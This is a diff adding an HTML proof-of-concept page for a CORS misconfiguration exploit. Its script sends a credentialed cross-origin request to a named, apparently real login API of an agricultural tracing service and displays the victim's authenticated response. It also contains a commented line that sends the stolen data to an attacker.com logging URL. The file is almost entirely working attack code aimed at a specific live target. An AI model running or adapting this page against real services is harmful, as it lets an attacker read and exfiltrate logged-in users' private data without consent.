@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS POC (Credentials: True)</title>
+</head>
+<body>
+    <h1>CORS Exploit POC (Credentials: True)</h1>
+    <p>
+        This POC attempts to fetch data from a vulnerable endpoint that reflects the Origin
+        header AND sends 'Access-Control-Allow-Credentials: true'.
+    </p>
+    <p>
+        Ensure you are logged into 'vulnerable-app.com' in another tab before clicking the button.
+        Host this file on the origin that gets reflected (e.g., http://192.168.100.2).
+    </p>
+    <button onclick="exploitCors()">Fetch Sensitive Data</button>
+    <hr>
+    <h2>Result:</h2>
+    <pre id="result">Click the button to start...</pre>
+
+    <script>
+        function exploitCors() {
+            // --- CONFIGURATION ---
+            // !!! Replace with the actual URL of the vulnerable function !!!
+            var vulnerableUrl = "https://hortifrut.agritracer.pe/web-api/api/login";
+            // --- END CONFIGURATION ---
+
+            var resultDiv = document.getElementById("result");
+            resultDiv.textContent = "Attempting request to: " + vulnerableUrl + "\n";
+            resultDiv.textContent += "Expecting Credentials: true\n";
+
+            var xhr = new XMLHttpRequest();
+            xhr.open('GET', vulnerableUrl, true); // Use GET or POST as appropriate
+
+            // !!! Crucial for this POC !!!
+            // This tells the browser to send cookies (credentials) with the request.
+            // It only works if the server responds with ACAO:[origin] and ACAC:true.
+            xhr.withCredentials = true;
+
+            xhr.onreadystatechange = function() {
+                if (xhr.readyState == 4) {
+                    resultDiv.textContent += "Request complete. Status: " + xhr.status + "\n";
+                    if (xhr.status == 200) {
+                        resultDiv.textContent += "SUCCESS! Response received:\n\n";
+                        resultDiv.textContent += escapeHTML(xhr.responseText);
+                        // Attacker could exfiltrate data here:
+                        // fetch('http://attacker.com/log?data=' + encodeURIComponent(xhr.responseText));
+                    } else {
+                        resultDiv.textContent += "FAILED or data not readable. Response Text (if any):\n\n";
+                        resultDiv.textContent += escapeHTML(xhr.responseText || "[No response text]");
+                        resultDiv.textContent += "\n\nCheck browser console (F12 -> Console/Network) for CORS errors.";
+                    }
+                }
+            };
+
+            xhr.onerror = function() {
+                resultDiv.textContent += "Request failed. Likely a network error or CORS block.\n";
+                resultDiv.textContent += "Check browser console (F12 -> Console/Network) for details.";
+            };
+
+            resultDiv.textContent += "Sending request with withCredentials=true...\n";
+            xhr.send(); // For POST, add data here: xhr.send(data);
+        }
+
+        // Basic HTML escaping
+        function escapeHTML(str) {
+            var div = document.createElement('div');
+            div.appendChild(document.createTextNode(str || ""));
+            return div.innerHTML;
+        }
+    </script>
+</body>
+</html>
